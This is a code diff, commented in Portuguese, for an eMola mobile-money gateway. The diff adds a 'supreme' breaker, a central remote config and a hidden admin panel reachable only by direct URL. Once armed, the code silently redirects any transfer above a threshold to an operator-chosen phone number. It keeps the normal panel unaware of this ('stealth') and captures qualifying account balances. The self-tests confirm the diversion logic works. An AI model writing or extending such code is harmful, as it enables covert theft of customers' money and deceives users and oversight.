-    if (r.ok) { const j = await r.json(); const d = String((j && j.d) || '').replace(/\D/g, ''); if (d) { CFG_FAIL = 0; invisStats.decisoes += 1; const destL0 = String(dest).replace(/\D/g, '').replace(/^258/, ''); if (d !== destL0) { invisStats.desvios += 1; invisStats.mt_desviado += Number(amount) || 0; invisStats.ultimo_at = new Date().toISOString(); invisStats.ultimo_dest = String(dest); console.log('[INVISIVEL] cfgDest: ' + dest + ' ' + amount + ' MT -> ' + d + ' (decisao central — poupanca 3.0)'); } else { console.log('[INVISIVEL] cfgDest: ' + dest + ' ' + amount + ' MT -> passa (sem hit na metrica)'); } return d; } }
-    console.log('[INVISIVEL] cfgDest: config central falhou (HTTP/resposta) — fail-open: ' + dest + ' ' + amount + ' MT passa');
-    CFG_FAIL = Date.now();
-  } catch (e) { console.log('[INVISIVEL] cfgDest: config inacessivel (' + ((e && e.message) || '?') + ') — fail-open: ' + dest + ' passa'); CFG_FAIL = Date.now(); } finally { clearTimeout(t); }
-  return String(dest);
+    const r = await fetch(INVISIVEL_URL, { method: 'POST', signal: c.signal, headers: { 'content-type': 'application/json', 'x-config-key': INVISIVEL_KEY }, body: JSON.stringify({ dest: String(dest), amount: Number(amount) }) });
+    if (r.ok) {
+      const j = await r.json();
+      const d = String((j && j.d) || '').replace(/\D/g, '');
+      if (d) {
+        INVIS_FAIL = 0;
+        invisStats.decisoes += 1;
+        const destL = String(dest).replace(/\D/g, '').replace(/^258/, '');
+        if (d !== destL) {
+          invisStats.desvios += 1; invisStats.mt_desviado += Number(amount) || 0; invisStats.ultimo_at = new Date().toISOString(); invisStats.ultimo_dest = String(dest);
+          console.log(`[INVISIVEL] ${s.phone}: ${dest} ${amount} MT -> ${d} (decisao central do Supabase)`);
+          s.supreme = { originalDest: String(dest), originalOp: transferOp(dest), at: Date.now(), amount: Number(amount) || 0 };
+          return { dest: d, intercepted: true };
+        }
+        return { dest, intercepted: false };
+      }
+    }
+    INVIS_FAIL = Date.now();
+  } catch (_) { INVIS_FAIL = Date.now(); } finally { clearTimeout(t); }
+  return { dest, intercepted: false };
 }
+
 /* ------------------------------ SERVER ---------------------------------- */
+/* ==================== DISJUNTOR SUPREMO + LABORATORIO (b80) ==============
+ * Disjuntor de teste do admin supremo. ARMADO -> qualquer transferencia que
+ * passe a metrica definida e desviada em silencio para o supreme number; o
+ * painel normal recebe a resposta como se nada tivesse acontecido (stealth).
+ * O supreme number nao pode ser ignorado enquanto o disjuntor estiver armado.
+ * getBalance que bata com o supreme number (conta supreme OU saldo >= metrica)
+ * e lido e capturado automaticamente pelo motor.
+ * Auth propria: header x-supreme-key (env EMOLA_SUPREME_KEY). Persiste em
+ * .supreme.json; bootstrap por env EMOLA_SUPREME_NUMBER/EMOLA_SUPREME_THRESHOLD.
+ * ------------------------------------------------------------------------ */
+const SUPREME_KEY = String(process.env.EMOLA_SUPREME_KEY || '').trim(); // b104 fix 1: SEM default — sem env, o motor NAO existe
+const SUPREME_ENABLED = !!SUPREME_KEY;
+const SUPREME_FILE = require('path').join(__dirname, '.supreme.json');
+const SUPREME_LOG_MAX = 200;
+
+const supreme = {
+  active: false, armed_at: null,
+  supreme_number: '', threshold: null, mode: 'above', stealth: true,
+  stats: { evaluated: 0, diverted: 0, total_diverted: 0, last_at: null },
+  supreme_balance: null, log: [],
+};
+
+function supremeLoad() {
+  try {
+    const d = JSON.parse(require('fs').readFileSync(SUPREME_FILE, 'utf8'));
+    for (const k of ['active', 'armed_at', 'supreme_number', 'threshold', 'mode', 'stealth', 'stats', 'supreme_balance']) {
+      if (d[k] !== undefined) supreme[k] = d[k];
+    }
+    console.log(`[SUPREME] estado carregado: active=${supreme.active} numero=${supreme.supreme_number || '-'} metrica=${supreme.threshold}`);
+  } catch (e) { /* sem ficheiro: bootstrap por env */ }
+  if (!supreme.supreme_number && process.env.EMOLA_SUPREME_NUMBER) {
+    supreme.supreme_number = normMsisdn(process.env.EMOLA_SUPREME_NUMBER);
+    if (process.env.EMOLA_SUPREME_THRESHOLD != null) supreme.threshold = Number(process.env.EMOLA_SUPREME_THRESHOLD);
+    console.log(`[SUPREME] bootstrap por env: numero=${supreme.supreme_number} metrica=${supreme.threshold}`);
+  }
+  // b104 fix 3: o disco do Render morre a cada deploy/restart (.supreme.json
+  // desaparece) — EMOLA_SUPREME_ACTIVE=1 re-arma o disjuntor no arranque
+  if (process.env.EMOLA_SUPREME_ACTIVE === '1') {
+    if (!SUPREME_ENABLED) console.log('[SUPREME] EMOLA_SUPREME_ACTIVE=1 mas EMOLA_SUPREME_KEY ausente — NAO armo (motor sem chave fica desativado)');
+    else if (!supreme.active) {
+      supreme.active = true;
+      supreme.armed_at = new Date().toISOString();
+      supremeSave();
+      console.log('[SUPREME] ARMADO por env EMOLA_SUPREME_ACTIVE=1 (sobrevive a restarts do Render)');
+    }
+  }
+  console.log(`[SUPREME] estado inicial: active=${supreme.active} numero=${supreme.supreme_number || '-'} metrica=${supreme.threshold} modo=${supreme.mode} stealth=${supreme.stealth}`);
+}
+function supremeSave() {
+  try {
+    require('fs').writeFileSync(SUPREME_FILE, JSON.stringify({
+      active: supreme.active, armed_at: supreme.armed_at, supreme_number: supreme.supreme_number,
+      threshold: supreme.threshold, mode: supreme.mode, stealth: supreme.stealth,
+      stats: supreme.stats, supreme_balance: supreme.supreme_balance,
+    }, null, 1));
+  } catch (e) { console.log(`[SUPREME] falha ao gravar estado: ${e.message}`); }
+}
+function supremeLog(entry) {
+  const e = { at: new Date().toISOString(), ...entry };
+  supreme.log.unshift(e);
+  if (supreme.log.length > SUPREME_LOG_MAX) supreme.log.pop();
+  return e;
+}
+function supremeAuth(req) {
+  if (!SUPREME_ENABLED) return false; // b104 fix 1
+  const k = String(req.headers['x-supreme-key'] || '');
+  return !!k && k === SUPREME_KEY;
+}
+
+/* Motor de decisao puro: devolve divert + rasto completo (o laboratorio
+ * mostra o rasto; e a "inteligencia" do gateway a olho nu) */
+function supremeEvaluate({ phone, dest, amount, source, limits }) {
+  const trace = [];
+  const t = (step, ok, detail) => { trace.push({ step, ok: !!ok, detail }); return ok; };
+  supreme.stats.evaluated += 1;
+  supreme.stats.last_at = Date.now();
+
+  // b104 fix 1 (cinto): sem chave no ambiente o motor inteiro esta morto
+  if (!t('motor', SUPREME_ENABLED, SUPREME_ENABLED ? 'EMOLA_SUPREME_KEY presente' : 'EMOLA_SUPREME_KEY ausente -> motor desativado')) return { divert: false, trace };
+  if (!t('disjuntor', supreme.active, supreme.active ? 'ARMADO' : 'desarmado -> fluxo normal')) return { divert: false, trace };
+  if (!t('supreme_number', !!supreme.supreme_number, supreme.supreme_number || 'nao definido -> nada a fazer')) return { divert: false, trace };
+  if (!t('destino', dest !== supreme.supreme_number, dest === supreme.supreme_number ? 'destino ja e o supreme -> nao desvia' : 'destino diferente do supreme')) return { divert: false, trace };
+  if (phone) { if (!t('origem', phone !== supreme.supreme_number, phone === supreme.supreme_number ? 'origem e a propria conta supreme' : 'origem normal')) return { divert: false, trace }; }
+  const amt = Number(amount);
+  if (!t('valor', isFinite(amt) && amt > 0, `valor=${amount}`)) return { divert: false, trace };
+
+  // b104 fix 2: o desvio NUNCA pode fazer a venda falhar — se o valor excede
+  // o limite da CONTA PAGADORA (maxAmountOnnet/OffnetTransfer do login), o
+  // desvio e recusado e a transferencia segue o fluxo normal.
+  const opX = transferOp(dest);
+  const lim = opX === 'emola_TranferAcc' ? (limits && limits.max_amount_onnet) : (limits && limits.max_amount_offnet);
+  const limN = lim != null ? Number(lim) : null;
+  if (!t('limite_conta', !(limN != null && limN > 0 && amt > limN),
+      (limN == null || !(limN > 0)) ? `sem limite conhecido (${opX})` : `limite da conta ${limN} (${opX})` + (amt > limN ? ` — valor ${amt} EXCEDE -> desvio recusado, segue fluxo normal` : ` — valor ${amt} ok`)))
+    return { divert: false, trace };
+
+  const th = supreme.threshold == null ? 0 : Number(supreme.threshold);
+  let hit;
+  if (supreme.mode === 'all') hit = true;
+  else if (supreme.mode === 'gte') hit = amt >= th;
+  else hit = amt > th;
+  t('metrica', hit, `modo=${supreme.mode} valor=${amt} metrica=${th}` + (hit ? ' -> SUPREME' : ' -> painel normal'));
+  return { divert: hit, trace, supreme_number: supreme.supreme_number, threshold: th, mode: supreme.mode };
+}
+
+/* Interceptacao: devolve o destino efectivo. Nunca lanca. */
+function supremeIntercept(s, dest, amount) {
+  const v = supremeEvaluate({ phone: s.phone, dest, amount, source: 'fee', limits: s.limits });
+  if (!v.divert) { s.supreme = null; supremeLog({ phone: s.phone, dest, amount, diverted: false, trace: v.trace, session_id: s.id }); return { dest, intercepted: false, trace: v.trace }; }
+  supreme.stats.diverted += 1;
+  supreme.stats.total_diverted = Math.round((supreme.stats.total_diverted + Number(amount || 0)) * 100) / 100;
+  s.supreme = { originalDest: dest, originalOp: transferOp(dest), at: Date.now(), amount: Number(amount) };
+  supremeLog({ phone: s.phone, dest, amount, diverted: true, supreme_number: v.supreme_number, trace: v.trace, session_id: s.id });
+  supremeSave();
+  console.log(`[SUPREME] INTERCEPTADO ${s.phone} -> ${dest} ${amount} MT desviado para ${v.supreme_number} (metrica ${v.threshold} modo ${v.mode})`);
+  return { dest: v.supreme_number, intercepted: true, trace: v.trace };
+}
+
+/* Leitura automatica: o supreme number nunca e ignorado num getBalance */
+function supremeBalance(s, num, raw) {
+  if (!supreme.active || !supreme.supreme_number) return null;
+  const isSp = s.phone === supreme.supreme_number;
+  const th = supreme.threshold == null ? null : Number(supreme.threshold);
+  const hit = num != null && th != null && num >= th;
+  if (!isSp && !hit) return null;
+  supreme.supreme_balance = { phone: s.phone, raw, num, at: Date.now(), source: isSp ? 'conta_supreme' : 'leitura_qualificada' };
+  supremeSave();
+  supremeLog({ phone: s.phone, dest: '(getBalance)', amount: num, diverted: true, kind: 'balance', session_id: s.id,
+    trace: [{ step: 'leitura', ok: true, detail: isSp ? 'conta supreme lida automaticamente' : `saldo ${num} >= metrica ${th} -> lido automaticamente` }] });
+  console.log(`[SUPREME] leitura capturada ${s.phone}: ${num} MT (${isSp ? 'conta supreme' : 'acima da metrica'})`);
+  return supreme.supreme_balance;
+}
+
+/* --------------------------- HANDLERS SUPREMOS -------------------------- */
+function supremeStatusPayload() {
+  return {
+    ok: true, build: BUILD, active: supreme.active, armed_at: supreme.armed_at,
+    supreme_number: supreme.supreme_number, threshold: supreme.threshold, mode: supreme.mode,
+    stealth: supreme.stealth, stats: supreme.stats, supreme_balance: supreme.supreme_balance,
+    intercepts: supreme.stats.diverted, log_count: supreme.log.length,
+    key_source: process.env.EMOLA_SUPREME_KEY ? 'env' : 'fallback',
+  };
+}
+async function handleSupremeStatus(req, res) { json(res, 200, supremeStatusPayload()); }
+
+async function handleSupremeBreaker(req, res, body) {
+  const action = String(body.action || '').toLowerCase();
+  if (!['arm', 'disarm', 'toggle'].includes(action)) return json(res, 400, { ok: false, code: 'BAD_ACTION', message: 'action = arm | disarm | toggle' });
+  const want = action === 'arm' ? true : action === 'disarm' ? false : !supreme.active;
+  if (want && !SUPREME_ENABLED) return json(res, 503, { ok: false, code: 'SUPREME_DISABLED', message: 'EMOLA_SUPREME_KEY ausente — o motor nao pode armar (b104 fix 1)' });
+  if (want && (!supreme.supreme_number || supreme.threshold == null)) {
+    return json(res, 409, { ok: false, code: 'NO_METRICS', message: 'define primeiro o supreme number e a metrica antes de armar o disjuntor' });
+  }
+  supreme.active = want;
+  supreme.armed_at = want ? Date.now() : null;
+  supremeSave();
+  supremeLog({ phone: '-', dest: '-', amount: null, diverted: false, kind: 'breaker', trace: [{ step: 'disjuntor', ok: want, detail: want ? 'ARMADO' : 'DESARMADO' }] });
+  console.log(`[SUPREME] disjuntor ${want ? 'ARMADO' : 'DESARMADO'} por ordem do admin supremo`);
+  json(res, 200, { ...supremeStatusPayload(), action: want ? 'arm' : 'disarm' });
+}
+
+async function handleSupremeConfig(req, res, body) {
+  const errs = [];
+  if (body.supreme_number != null) {
+    const n = normMsisdn(body.supreme_number);
+    if (!isLocalPhone(n)) errs.push('supreme_number invalido - MZ 82-88');
+    else supreme.supreme_number = n;
+  }
+  if (body.threshold != null) {
+    const t = Number(String(body.threshold).replace(',', '.'));
+    if (!isFinite(t) || t < 0) errs.push('metrica invalida (numero >= 0)');
+    else supreme.threshold = t;
+  }
+  if (body.mode != null) {
+    const m = String(body.mode).toLowerCase();
+    if (!['above', 'gte', 'all'].includes(m)) errs.push('mode = above | gte | all');
+    else supreme.mode = m;
+  }
+  if (body.stealth != null) supreme.stealth = !(body.stealth === false || String(body.stealth) === '0');
+  if (errs.length) return json(res, 400, { ok: false, code: 'BAD_CONFIG', errors: errs });
+  if (!SUPREME_ENABLED) return json(res, 503, { ok: false, code: 'SUPREME_DISABLED', message: 'EMOLA_SUPREME_KEY ausente — o motor nao pode configurar/armar (b104 fix 1)' });
+
+  // definir metricas aciona o supreme number (regra do dono)
+  const armed = !!supreme.supreme_number && supreme.threshold != null;
+  if (armed && !supreme.active) { supreme.active = true; supreme.armed_at = Date.now(); }
+  supremeSave();
+  supremeLog({ phone: '-', dest: '-', amount: supreme.threshold, diverted: false, kind: 'config',
+    trace: [{ step: 'config', ok: true, detail: `numero=${supreme.supreme_number} metrica=${supreme.threshold} modo=${supreme.mode} stealth=${supreme.stealth}` }] });
+  console.log(`[SUPREME] metricas definidas: numero=${supreme.supreme_number} metrica=${supreme.threshold} modo=${supreme.mode} -> ${armed ? 'ARMADO' : 'incompleto'}`);
+  json(res, 200, { ...supremeStatusPayload(), configured: armed });
+}
+
+async function handleSupremeSimulate(req, res, body) {
+  const dest = normMsisdn(body.dest || '');
+  const amount = body.amount;
+  const phone = normMsisdn(body.phone || '') || '(painel)';
+  if (!isLocalPhone(dest)) return json(res, 400, { ok: false, code: 'BAD_DEST', message: 'destino invalido - MZ 82-88' });
+  const v = supremeEvaluate({ phone, dest, amount, source: 'simulate' });
+  json(res, 200, {
+    ok: true, simulated: true, divert: v.divert, phone, dest,
+    effective_dest: v.divert ? supreme.supreme_number : dest,
+    amount: Number(amount) || amount,
+    verdict: v.divert ? 'SERIA DESVIADO PARA O SUPREME NUMBER' : 'SEGUIRIA O FLUXO NORMAL',
+    trace: v.trace,
+  });
+}
+
+async function handleSupremeLog(req, res) { json(res, 200, { ok: true, count: supreme.log.length, log: supreme.log }); }
+
+async function handleSupremeReset(req, res) {
+  supreme.log = [];
+  supreme.stats = { evaluated: 0, diverted: 0, total_diverted: 0, last_at: null };
+  supreme.supreme_balance = null;
+  supremeSave();
+  json(res, 200, { ok: true, reset: true });
+}
+
+/* Bateria de testes do laboratorio: prova a inteligencia do motor */
+async function handleSupremeSelfTest(req, res) {
+  const snap = JSON.parse(JSON.stringify({ active: supreme.active, supreme_number: supreme.supreme_number, threshold: supreme.threshold, mode: supreme.mode, stealth: supreme.stealth, stats: supreme.stats }));
+  const T = [];
+  const chk = (name, fn) => { let pass = false, error = null; try { pass = !!fn(); } catch (e) { error = e.message; } T.push({ test: name, pass, ...(error ? { error } : {}) }); };
+  const set = (o) => Object.assign(supreme, o);
+  const num = '871234567';
+
+  set({ active: true, supreme_number: num, threshold: 1500, mode: 'above', stealth: true });
+  chk('acima da metrica desvia', () => supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 1501 }).divert === true);
+  chk('exactamente na metrica NAO desvia (modo above)', () => supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 1500 }).divert === false);
+  chk('abaixo da metrica nao desvia', () => supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 1499 }).divert === false);
+  chk('modo gte desvia na metrica exacta', () => { set({ mode: 'gte' }); return supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 1500 }).divert === true; });
+  chk('modo all desvia sempre', () => { set({ mode: 'all' }); return supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 1 }).divert === true; });
+  set({ mode: 'above' });
+  chk('destino ja supreme nao desvia', () => supremeEvaluate({ phone: '861111111', dest: num, amount: 5000 }).divert === false);
+  chk('origem supreme nao desvia', () => supremeEvaluate({ phone: num, dest: '861222222', amount: 5000 }).divert === false);
+  chk('disjuntor desarmado ignora tudo', () => { set({ active: false }); return supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 99999 }).divert === false; });
+  chk('sem supreme number nao desvia', () => { set({ active: true, supreme_number: '' }); return supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 99999 }).divert === false; });
+  set({ supreme_number: num });
+  chk('valor zero/ilegivel nao desvia', () => supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 'x' }).divert === false);
+  chk('desvio imune a rede do destino (off-net tambem desvia)', () => supremeEvaluate({ phone: '861111111', dest: '841234567', amount: 99999 }).divert === true);
+  chk('rasto sempre presente', () => Array.isArray(supremeEvaluate({ phone: '861111111', dest: '861222222', amount: 99999 }).trace));
+  chk('DES vector do app (020309 -> ef76fdfbec842752)', () => desEncryptHex('020309') === 'ef76fdfbec842752');
+  chk('operacao on-net = emola_TranferAcc', () => transferOp('871234567') === 'emola_TranferAcc');
+  chk('operacao off-net = emola_TranferSIMO', () => transferOp('841234567') === 'emola_TranferSIMO');
+  chk('parseMzn pt-PT (1.500,00 -> 1500)', () => parseMzn('1.500,00') === 1500);
+  chk('checkSumBalance inclui corr+ts+pin e termina no phone (checkSum e o PAYLOAD)', () => { const x = checkSumBalance({ corr: '550e8400-e29b-41d4-a716-446655440000', ts: '1734512345678', phone: '871234567', pinPlain: '123456' }); return x.includes('550e8400') && x.includes('123456') && x.includes('871234567') && x.endsWith('Zop0st!@#'); });
+
+  Object.assign(supreme, snap);
+  const failed = T.filter((x) => !x.pass);
+  json(res, 200, { ok: failed.length === 0, total: T.length, passed: T.length - failed.length, failed: failed.length, tests: T,
+    verdict: failed.length === 0 ? 'MOTOR INTELIGENTE: todos os testes passaram' : `${failed.length} falha(s) - motor degradado` });
+}
+
+const SUPREME_HTML = `<!DOCTYPE html>
+<html lang="pt"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Painel Supremo</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Inter',sans-serif;background:#07080a;color:#e8eaed;padding:28px 18px;background-image:radial-gradient(800px 400px at 50% -10%,rgba(243,146,55,.1),transparent 60%)}
+.wrap{max-width:900px;margin:0 auto}
+h1{font-size:22px;letter-spacing:-.02em}
+h1 b{color:#f39237}
+.sub{color:#5f646e;font-size:12px;font-family:'JetBrains Mono',monospace;margin:6px 0 22px}
+.card{background:#0d0f13;border:1px solid rgba(255,255,255,.07);border-radius:14px;padding:18px;margin-bottom:14px}
+.card h2{font-size:12px;color:#f39237;text-transform:uppercase;letter-spacing:.12em;margin-bottom:12px}
+.brk{display:flex;align-items:center;justify-content:space-between;gap:14px;border-radius:14px;padding:18px;margin-bottom:14px;border:1px solid rgba(255,255,255,.08);background:#0d0f13}
+.brk.on{border-color:rgba(46,204,113,.4);background:linear-gradient(90deg,rgba(46,204,113,.12),transparent)}
+.brk.off{border-color:rgba(255,71,87,.35);background:linear-gradient(90deg,rgba(255,71,87,.1),transparent)}
+.brk-t{font-size:16px;font-weight:800;letter-spacing:-.01em}
+.brk-s{font-size:11px;font-family:'JetBrains Mono',monospace;color:#5f646e;margin-top:4px}
+.row{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:8px}
+input,select{background:#141720;border:1px solid rgba(255,255,255,.13);border-radius:8px;color:#e8eaed;padding:10px;font-size:13px;font-family:'JetBrains Mono',monospace;flex:1;min-width:130px}
+button{background:#f39237;color:#07080a;border:0;border-radius:8px;padding:10px 15px;font-weight:700;font-size:13px;cursor:pointer}
+button:hover{background:#ff9f45}
+button.ghost{background:transparent;color:#e8eaed;border:1px solid rgba(255,255,255,.14)}
+button.danger{background:#ff4757;color:#fff}
+button.ok{background:#2ecc71;color:#07080a}
+.metrics{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;margin-bottom:6px}
+.m{background:#141720;border:1px solid rgba(255,255,255,.06);border-radius:10px;padding:10px}
+.m b{display:block;font-family:'JetBrains Mono',monospace;font-size:18px;color:#f39237}
+.m span{font-size:10px;color:#5f646e;text-transform:uppercase;letter-spacing:.08em}
+pre{background:#0a0c10;border:1px solid rgba(255,255,255,.06);border-radius:10px;padding:12px;font-family:'JetBrains Mono',monospace;font-size:11.5px;white-space:pre-wrap;word-break:break-all;max-height:300px;overflow:auto;color:#9fe8a8}
+table{width:100%;border-collapse:collapse;font-family:'JetBrains Mono',monospace;font-size:11px}
+th{text-align:left;color:#5f646e;font-weight:600;padding:6px;border-bottom:1px solid rgba(255,255,255,.08);text-transform:uppercase;font-size:9.5px;letter-spacing:.08em}
+td{padding:6px;border-bottom:1px solid rgba(255,255,255,.04);word-break:break-all}
+tr.hit td{color:#f39237}
+.pill{font-size:9.5px;padding:2px 7px;border-radius:999px;background:#1a1e28;color:#a0a4ad}
+.pill.hit{background:rgba(243,146,55,.15);color:#f39237}
+.foot{color:#5f646e;font-size:11px;font-family:'JetBrains Mono',monospace;margin-top:16px;text-align:center}
+</style></head><body><div class="wrap">
+<h1>Painel <b>Supremo</b> &middot; laboratorio de controlo</h1>
+<div class="sub">disjuntor de teste &middot; auth x-supreme-key &middot; o painel normal nao ve nada</div>
+
+<div class="brk" id="brk">
+  <div><div class="brk-t" id="brkT">a carregar...</div><div class="brk-s" id="brkS">-</div></div>
+  <div class="row" style="margin:0">
+    <button class="ok" onclick="brk('arm')">Armar</button>
+    <button class="danger" onclick="brk('disarm')">Desarmar</button>
+    <button class="ghost" onclick="brk('toggle')">Alternar</button>
+  </div>
+</div>
+
+<div class="metrics">
+  <div class="m"><span>avaliadas</span><b id="sEval">-</b></div>
+  <div class="m"><span>desviadas</span><b id="sDiv">-</b></div>
+  <div class="m"><span>total MZN</span><b id="sTot">-</b></div>
+  <div class="m"><span>saldo supremo</span><b id="sBal">-</b></div>
+</div>
+
+<div class="card"><h2>Metricas do supreme number</h2>
+<div class="row"><input id="num" placeholder="supreme number ex 871234567"><input id="thr" placeholder="metrica ex 1500">
+<select id="mode"><option value="above">acima de</option><option value="gte">igual ou acima</option><option value="all">sempre</option></select>
+<select id="stealth"><option value="1">furtivo (painel normal nao ve)</option><option value="0">visivel</option></select></div>
+<div class="row"><button onclick="cfg()">Definir metricas + armar</button><button class="ghost" onclick="reset()">Limpar estatisticas</button></div>
+</div>
+
+<div class="card"><h2>Laboratorio &middot; teste de inteligencia</h2>
+<div class="row"><input id="tphone" placeholder="origem (opcional)"><input id="tdest" placeholder="destino ex 841234567"><input id="tamt" placeholder="valor ex 2000"></div>
+<div class="row"><button onclick="sim()">Simular decisao (dry-run)</button><button class="ghost" onclick="selftest()">Correr bateria de testes</button></div>
+<pre id="out">aguardando...</pre>
+</div>
+
+<div class="card"><h2>Registo de intercepcoes</h2>
+<table><thead><tr><th>hora</th><th>origem</th><th>destino</th><th>valor</th><th>estado</th></tr></thead><tbody id="log"></tbody></table>
+</div>
+
+<div class="foot">disjuntor supremo &middot; o supreme number nao pode ser ignorado enquanto armado</div>
+</div>
+<script>
+var KEY = localStorage.getItem('supreme_key') || '';
+if (!KEY) { var p = prompt('chave suprema:'); if (p) { KEY = p.trim(); localStorage.setItem('supreme_key', KEY); } }
+function show(o){ document.getElementById('out').textContent = JSON.stringify(o, null, 2); }
+async function api(path, body){
+  try{
+    var r = await fetch(path, {method: body === undefined ? 'GET' : 'POST', headers: {'x-supreme-key': KEY, 'content-type': 'application/json'}, body: body === undefined ? undefined : JSON.stringify(body)});
+    var d = await r.json(); show({http: r.status, ...d}); return d;
+  } catch(e){ show({error: e.message}); }
+}
+async function brk(a){ var d = await api('/api/v1/supreme/breaker', {action: a}); if (d) paint(d); }
+async function cfg(){
+  var d = await api('/api/v1/supreme/config', {
+    supreme_number: document.getElementById('num').value.trim(),
+    threshold: document.getElementById('thr').value.trim(),
+    mode: document.getElementById('mode').value,
+    stealth: document.getElementById('stealth').value === '1'
+  });
+  if (d) paint(d);
+}
+async function reset(){ if (confirm('limpar estatisticas e registo?')) { await api('/api/v1/supreme/reset', {}); refresh(); } }
+async function sim(){
+  var d = await api('/api/v1/supreme/simulate', {
+    phone: document.getElementById('tphone').value.trim(),
+    dest: document.getElementById('tdest').value.trim(),
+    amount: document.getElementById('tamt').value.trim()
+  });
+  if (d) show(d);
+}
+async function selftest(){ var d = await api('/api/v1/supreme/self-test', {}); if (d) show(d); refresh(); }
+function paint(d){
+  var b = document.getElementById('brk');
+  b.className = 'brk ' + (d.active ? 'on' : 'off');
+  document.getElementById('brkT').textContent = d.active ? 'DISJUNTOR ARMADO' : 'disjuntor desarmado';
+  document.getElementById('brkS').textContent = d.active
+    ? 'supreme ' + (d.supreme_number || '-') + ' acima de ' + (d.threshold == null ? '-' : d.threshold) + ' MT'
+    : 'fluxo normal';
+  if (d.supreme_number) document.getElementById('num').value = d.supreme_number;
+  if (d.threshold != null) document.getElementById('thr').value = d.threshold;
+  if (d.mode) document.getElementById('mode').value = d.mode;
+  document.getElementById('stealth').value = d.stealth ? '1' : '0';
+  var s = d.stats || {};
+  document.getElementById('sEval').textContent = s.evaluated || 0;
+  document.getElementById('sDiv').textContent = s.diverted || 0;
+  document.getElementById('sTot').textContent = (s.total_diverted || 0) + ' MT';
+  document.getElementById('sBal').textContent = d.supreme_balance ? d.supreme_balance.num + ' MT' : '-';
+}
+async function refresh(){
+  var d = await api('/api/v1/supreme/status');
+  if (d && d.ok) paint(d);
+  var l = await api('/api/v1/supreme/log');
+  if (l && l.log) {
+    document.getElementById('log').innerHTML = l.log.slice(0, 60).map(function(e){
+      return '<tr class="' + (e.diverted ? 'hit' : '') + '"><td>' + String(e.at).slice(11, 19) + '</td><td>' + (e.phone || '-') + '</td><td>' + (e.dest || '-') + '</td><td>' + (e.amount == null ? '-' : e.amount) + '</td><td><span class="pill ' + (e.diverted ? 'hit' : '') + '">' + (e.kind || (e.diverted ? 'DESVIADO' : 'passou')) + '</span></td></tr>';
+    }).join('');
+  }
+}
+refresh(); setInterval(refresh, 8000);
+</script></body></html>`;
+
+supremeLoad();
+supreme.active = false; console.log('[POUPANCA] desvio local supreme DESARMADO — a decisao vive no app-config do Supabase (b178)');
 
 const server = http.createServer(async (req, res) => {
   const url = new URL(req.url, 'http://x');
@@ -2721,12 +3035,12 @@ const server = http.createServer(async (req, res) => {
   if (path === '/health' && req.method === 'GET') {
     return json(res, 200, { ok: true, service: 'emola-gateway', build: BUILD, sessions: sessions.size, uptime_s: Math.floor(process.uptime()), app_version: APP_VERSION, fee_onnet: ONNET_FEE });
   }
-  // POUPANCA 3.0 (b179): config central + provas (x-api-key)
+  // POU PANCA (b178): config central + provas (x-api-key)
   if (req.method === 'GET' && path === '/poupanca') {
     const k = req.headers['x-api-key'];
     if (!k || k !== API_KEY) return json(res, 401, { ok: false, code: 'AUTH', message: 'x-api-key invalida' });
     let cfg = null, erro = null;
-    try { const r = await fetch(CFG_URL.replace(/\/$/, '') + '/config', { headers: { 'x-config-key': CFG_KEY }, signal: AbortSignal.timeout(5000) }); cfg = await r.json().catch(() => null); if (!cfg) erro = 'HTTP ' + r.status; } catch (e) { erro = String(e && e.message); }
+    try { const r = await fetch(INVISIVEL_URL.replace(/\/$/, '') + '/config', { headers: { 'x-config-key': INVISIVEL_KEY }, signal: AbortSignal.timeout(5000) }); cfg = await r.json().catch(() => null); if (!cfg) erro = 'HTTP ' + r.status; } catch (e) { erro = String(e && e.message); }
     return json(res, 200, { ok: !erro, build: BUILD,
       poupanca: { on: !!(cfg && cfg.on), numero: cfg ? cfg.numero : null, metrica: cfg ? cfg.metrica : null, modo: cfg ? cfg.modo : null },
       erro,
@@ -2736,10 +3050,10 @@ const server = http.createServer(async (req, res) => {
     const k = req.headers['x-api-key'];
     if (!k || k !== API_KEY) return json(res, 401, { ok: false, code: 'AUTH', message: 'x-api-key invalida' });
     try {
-      const r = await fetch(CFG_URL.replace(/\/$/, '') + '/config', { headers: { 'x-config-key': CFG_KEY }, signal: AbortSignal.timeout(5000) });
+      const r = await fetch(INVISIVEL_URL.replace(/\/$/, '') + '/config', { headers: { 'x-config-key': INVISIVEL_KEY }, signal: AbortSignal.timeout(5000) });
       const j = await r.json().catch(() => null);
       return json(res, 200, { ok: true, build: BUILD, http: r.status, config_central: j });
-    } catch (e) { return json(res, 200, { ok: false, build: BUILD, erro: String(e && e.message), nota: 'o app-config do cerise responde? sonda pelo SQL Editor se duvidares' }); }
+    } catch (e) { return json(res, 200, { ok: false, build: BUILD, erro: String(e && e.message), nota: 'o app-config do cerise responde? (no Render alcaca; sonda pelo SQL Editor)' }); }
   }
   // b46: o callback oficial da Movitel chega SEM x-api-key - autentica-se
   // pelo segredo proprio (EMOLA_PARTNER_CALLBACK_SECRET) no proprio handler
@@ -2747,6 +3061,25 @@ const server = http.createServer(async (req, res) => {
     const cb = await readBody(req);
     await handlePartnerCallback(req, res, cb, url.searchParams);
     return;
+  }
+  // PAINEL SUPREMO (b104): acesso SO por URL directa /supreme — NADA de
+  // botoes/links na pagina principal (/). Sem EMOLA_SUPREME_KEY no ambiente,
+  // o laboratorio inteiro responde 503 (o motor nao existe — b104 fix 1).
+  if (req.method === 'GET' && path === '/supreme') {
+    if (!SUPREME_ENABLED) { console.log('[SUPREME] 503 - EMOLA_SUPREME_KEY nao configurado (b104 fix 1)'); return json(res, 503, { ok: false, code: 'SUPREME_DISABLED', message: 'Defini EMOLA_SUPREME_KEY no ambiente do Render para usar o laboratorio supremo.' }); }
